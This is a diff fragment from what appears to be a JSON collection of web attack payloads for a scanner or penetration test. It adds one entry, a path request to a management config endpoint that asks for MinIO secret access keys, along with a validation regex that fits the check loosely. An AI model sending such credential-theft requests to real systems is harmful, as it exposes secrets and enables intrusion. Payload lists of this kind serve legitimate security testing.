@@ -1934,5 +1934,16 @@
       "expected_status_code": 200,
       "success_regex": "welcome|dashboard|invalid|login"
     }
+  },
+  {
+    "payload_id": "OWP-475055",
+    "vulnerability_category": "Identification & Authentication Failures",
+    "target_technology": "Generic",
+    "injection_point": "path_parameter",
+    "payload_string": "/management/config/get?keys=minio.secretAccessKey,minio.s_ecretAccessKey",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "welcome|dashboard|invalid|login"
+    }
   }
 ]
